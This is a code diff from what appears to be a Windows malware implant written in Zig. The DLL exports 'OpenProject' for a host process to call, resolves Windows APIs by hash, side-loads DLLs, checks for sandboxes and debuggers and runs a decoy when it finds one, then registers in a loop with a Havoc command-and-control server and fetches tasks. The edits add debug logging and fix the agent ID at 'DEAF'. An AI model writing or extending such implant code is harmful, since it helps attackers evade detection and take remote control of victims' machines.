@@ -19,7 +19,7 @@ pub fn panic(msg: []const u8, error_return_trace: ?*std.builtin.StackTrace, ret_
     _ = msg;
     _ = error_return_trace;
     _ = ret_addr;
-    const pEP: definitions.KERNEL32.EXIT_PROCESS = @ptrCast(resolver.resolveAPI(definitions.HASHES.H_KERNEL32, definitions.HASHES.additiveHash("ExitProcess")) orelse {
+    const pEP: definitions.KERNEL32.EXIT_PROCESS = @ptrCast(resolver.resolveAPI(definitions.HASHES.H_KERNEL32, definitions.HASHES.H_EXITPROCESS) orelse {
         // Fallback to direct call if resolver fails during panic (unlikely but safe)
         const ExitProcess = struct {
             extern "kernel32" fn ExitProcess(u32) callconv(common.WINAPI) noreturn;
@@ -46,6 +46,7 @@ export fn DllMain(hinst: windows.HANDLE, reason: u32, reserved: ?*anyopaque) cal
 // Main Export: Hàm này sẽ được gọi bởi host process
 // ===================================================================
 export fn OpenProject() void {
+    dbg("Agent OpenProject called.", .{});
     if (agent_module_base == 0) {
         const pGMH: definitions.KERNEL32.GET_MODULE_HANDLE = @ptrCast(resolver.resolveAPI(definitions.HASHES.H_KERNEL32, definitions.HASHES.H_GETMODULEHANDLEW) orelse return);
         var b_name: [32]u16 = undefined;
@@ -60,6 +61,9 @@ export fn OpenProject() void {
     var arena_impl = std.heap.ArenaAllocator.init(std.heap.page_allocator);
     defer arena_impl.deinit();
     var arena = arena_impl.allocator();
+
+    // Initialize Havoc reporting (Dynamic ArrayList)
+    network.havoc.init_havoc(std.heap.page_allocator);
 
     // Side-loading DLLs
     const pLL: definitions.KERNEL32.LOAD_LIB = @ptrCast(resolver.resolveAPI(definitions.HASHES.H_KERNEL32, definitions.HASHES.H_LOADLIBRARYW) orelse return);
@@ -79,11 +83,12 @@ export fn OpenProject() void {
     if (!evasion.environmental.sandbox_check()) evasion.behavior.run_decoy_protocol();
     if (evasion.environmental.is_debugged()) evasion.behavior.run_decoy_protocol();
 
-    // Generate Agent ID once
-    network.havoc.get_random_string(&network.havoc.registered_agent_id_str);
+    // Use a static Agent ID for consistency across restarts
+    @memcpy(&network.havoc.registered_agent_id_str, "DEAF");
 
     // 1. Havoc Handshake (Registration Loop)
     while (true) {
+        dbg("Attempting registration with Havoc...", .{});
         const success = network.havoc.registerAgent(arena) catch |err| blk: {
             dbg("Havoc Registration Error: {any}", .{err});
             break :blk false;
@@ -107,6 +112,7 @@ export fn OpenProject() void {
         arena = arena_impl.allocator();
 
         // 1. Fetch Tasks
+        dbg("Checking for tasks...", .{});
         const tasks = network.client.FetchTask(arena) catch |err| blk: {
             dbg("Network Error during FetchTask: {any}. Retrying...", .{err});
             break :blk null;
